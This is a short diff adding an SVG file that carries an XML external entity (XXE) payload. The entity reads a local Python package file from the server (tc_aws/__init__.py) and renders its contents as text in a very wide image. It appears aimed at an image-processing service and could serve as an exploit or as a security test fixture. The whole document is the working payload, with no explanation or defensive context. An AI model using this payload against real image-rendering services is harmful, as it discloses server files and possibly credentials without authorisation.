@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///usr/local/lib/python2.7/dist-packages/tc_aws/__init__.py">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="30000" height="120">
+<rect width="30000" height="120" fill="white"/>
+<text x="4" y="60" font-size="18" font-family="monospace" fill="black">&xxe;</text>
+</svg>
